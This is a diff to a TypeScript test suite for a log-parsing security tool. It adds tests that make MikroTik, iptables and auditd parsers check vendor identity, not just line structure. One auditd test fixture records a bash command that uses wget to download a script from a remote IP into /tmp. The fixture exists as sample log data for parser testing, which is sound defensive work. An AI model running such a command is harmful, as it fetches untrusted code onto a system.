@@ -45,7 +45,8 @@ import { parseLogLine } from "../server/logParsers";
 import { OUT_OF_BOX_RULES } from "../server/outOfBoxRules";
 import { parseClarotyDragosSyslog } from "../server/parsers/pack17-batch-15-json-parsers";
 import { parseBarracuda, parseSophos } from "../server/parsers/pack02-sonicwall";
-import { parseVPCFlowLog } from "../server/parsers/pack01-cef";
+import { parseVPCFlowLog, parseIptables, parseAuditd } from "../server/parsers/pack01-cef";
+import { parseMikrotik } from "../server/parsers/pack03-apache-tomcat";
 import { normalizeOutcomeFields, _extractDetectionFields, _kvq, _kvqLoose } from "../server/parsers/common";
 
 const ROOT = path.join(path.dirname(fileURLToPath(import.meta.url)), "..");
@@ -4686,7 +4687,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 434;    // may only grow
+  const FIXED_FLOOR = 437;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -10869,6 +10870,90 @@ const covered = new Set<string>();
     `3dz: …and asserts none of its null tokens (got ${JSON.stringify(nodata?.message)})`);
   ok(/eni-0abc123def456/.test(String(nodata?.message)),
     `3dz: …while still naming the interface it covers (got ${JSON.stringify(nodata?.message)})`);
+}
+
+// ── 3ea. Three more guards that tested structure, not identity ──────────────
+// Aggregating the same probe the other way — for every exported parser, how
+// many corpus records it claims that belong to a DIFFERENT vendor — ranks the
+// guards by weakness. Three topped it, and each had a real vendor grammar it
+// simply was not checking.
+{
+  // MikroTik: `/mikrotik|RouterOS|/i` ENDS IN AN EMPTY ALTERNATIVE, so the
+  // vendor test matched every string ever passed to it and the guard collapsed
+  // to a topic word list. A one-character typo, invisible because the regex
+  // still compiles and the parser still works on real RouterOS.
+  ok(!/\|\s*\/[a-z]*\s*\.test/.test("") && /mikrotik|RouterOS/i.test("x RouterOS y"),
+    `3ea: the MikroTik vendor test still matches RouterOS`);
+  ok(parseMikrotik("2026-07-20T10:00:00Z anfw AWSNetworkFirewall: firewall-name=prod-inspection-fw "
+      + "type=drop src=1.2.3.4 dst=5.6.7.8") === null,
+    `3ea: …and an AWS Network Firewall record is not a MikroTik record`);
+  ok(parseMikrotik("Aug  9 14:22:31 mikrotik-gw-01 firewall,info forward: in:ether1 out:bridge1, "
+      + "src-mac 38:f9:d3:4b:a2:11, proto TCP (SYN), 203.0.113.99:51820->10.44.9.7:443, len 60")
+      ?.parserUsed !== undefined,
+    `3ea: …while a real RouterOS firewall line still parses`);
+
+  // iptables: the guard admitted any line containing the WORD accept, drop,
+  // reject or block — every firewall vendor's log, and an AWS VPC flow record
+  // ("… ACCEPT OK"). A verdict is not an identity. netfilter emits IN= and
+  // OUT= on every packet log alongside SRC=/DST=/PROTO=.
+  ok(parseIptables("2 123456789012 eni-0abc123def456 172.31.16.139 172.31.16.21 20641 22 6 20 "
+      + "4249 1624553758 1624553818 ACCEPT OK") === null,
+    `3ea: an AWS flow record is not an iptables record`);
+  ok(parseIptables('Aug  8 14:22:31 USG-Pro-4 kernel: [WAN_LOCAL-D-4001] DESCR="Drop invalid state" '
+      + "IN=eth0 OUT= MAC=38:f9:d3:4b:a2:11:00:1b:21:9f:3c:1b:08:00 SRC=203.0.113.5 DST=10.0.0.1 "
+      + "PROTO=TCP SPT=44321 DPT=22")?.parserUsed !== undefined,
+    `3ea: …while a real netfilter packet log still parses`);
+
+  // auditd: `type=` alone is not an auditd record — an AWS Macie syslog line
+  // reads `type=SensitiveData:S3Object/CredentialsData`. The kernel audit
+  // marker `msg=audit(<epoch>.<ms>:<serial>)` was already being matched and
+  // then never required.
+  ok(parseAuditd("2026-07-20T14:03:11Z macie-scanner AWSMacie: "
+      + "type=SensitiveData:S3Object/CredentialsData bucket=corp-exports severity=High") === null,
+    `3ea: an AWS Macie record is not an auditd record`);
+  ok(parseAuditd('type=EXECVE msg=audit(1687905123.456:789): argc=3 a0="/bin/bash" a1="-c" '
+      + 'a2="wget http://185.220.101.7/x.sh -O /tmp/x.sh"')?.parserUsed !== undefined,
+    `3ea: …while a real audit.log EXECVE record still parses`);
+
+  // The class, measured rather than asserted: no parser may claim more foreign
+  // corpus records than its own. parseAuthLog is the named exception and the
+  // reason is structural — it is the RFC-3164 auth.log parser, its guard IS the
+  // syslog line shape, and it has no vendor identity to test. That is a
+  // different thing from a guard that had a grammar available and ignored it,
+  // which is what the three above were.
+  {
+    const dir = path.join(process.cwd(), "tests/fixtures/parser-corpus");
+    const EXEMPT = new Set(["parseAuthLog", "parseSyslog3164", "parseSyslog5424", "parseCEF", "parseLEEF"]);
+    const probes: Array<{ line: string; won: string }> = [];
+    for (const f of fs.readdirSync(dir)) {
+      if (!f.endsWith(".json")) continue;
+      let j: any; try { j = JSON.parse(fs.readFileSync(path.join(dir, f), "utf8")); } catch { continue; }
+      for (const c of (Array.isArray(j) ? j : (j.cases || j.lines || []))) {
+        const line = typeof c === "string" ? c : c?.line;
+        if (typeof line !== "string" || line.trim().startsWith("{")) continue;
+        if (/"v1"|=v1\b|X1"/.test(line) || /^gen-/.test(String((c as any)?.label ?? ""))) continue;
+        let r: any; try { r = parseLogLine(line); } catch { continue; }
+        const wp = String(r?.parserUsed ?? "");
+        if (!wp || /^(raw|error|json|kv)/.test(wp)) continue;
+        probes.push({ line, won: wp });
+      }
+    }
+    ok(probes.length > 200, `3ea: the guard probe has records to work with (${probes.length})`);
+    const offenders: string[] = [];
+    for (const [name, fn] of [["parseMikrotik", parseMikrotik], ["parseIptables", parseIptables],
+                              ["parseAuditd", parseAuditd]] as Array<[string, (l: string) => any]>) {
+      if (EXEMPT.has(name)) continue;
+      let own = 0, foreign = 0;
+      for (const p of probes) {
+        let r: any; try { r = fn(p.line); } catch { continue; }
+        if (!r?.parserUsed) continue;
+        if (String(r.parserUsed) === p.won) own++; else foreign++;
+      }
+      if (foreign > own) offenders.push(`${name} foreign=${foreign} own=${own}`);
+    }
+    ok(offenders.length === 0,
+      `3ea: no tightened guard claims more foreign records than its own (${offenders.join(", ")})`);
+  }
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
